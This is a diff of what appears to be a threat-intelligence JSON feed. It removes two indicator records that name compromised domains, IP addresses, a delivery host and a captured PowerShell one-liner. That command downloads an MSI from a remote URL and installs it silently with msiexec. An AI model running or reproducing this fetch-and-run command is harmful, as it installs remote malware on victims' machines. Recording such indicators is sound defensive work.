@@ -40906,43 +40906,5 @@
     ],
     "ReportId": "cmwd0kzla0flu0omlmolvqknu",
     "ScannedAt": "2026-11-12T03:54:44.185000+00:00"
-  },
-  {
-    "UrlDomain": "negativefeedback.co.uk",
-    "DeliveryUrl": [
-      "softsyncizobrazie.net"
-    ],
-    "PayloadUrl": [
-      "http://softsyncizobrazie.net/x"
-    ],
-    "IP": [
-      "77.72.2.97"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"http://softsyncizobrazie[.]net/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "http://softsyncizobrazie.net/x"
-    ],
-    "ReportId": "cmwczsyh00fjs0omlcpl08ms7",
-    "ScannedAt": "2026-11-12T03:32:56.379000+00:00"
-  },
-  {
-    "UrlDomain": "islamabadhospital.com",
-    "DeliveryUrl": [
-      "softsyncizobrazie.net"
-    ],
-    "PayloadUrl": [
-      "http://softsyncizobrazie.net/x"
-    ],
-    "IP": [
-      "217.21.88.84"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"http://softsyncizobrazie[.]net/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "http://softsyncizobrazie.net/x"
-    ],
-    "ReportId": "cmwczsy7h0fjp0omltp7h00pn",
-    "ScannedAt": "2026-11-12T03:32:54.965000+00:00"
   }
 ]
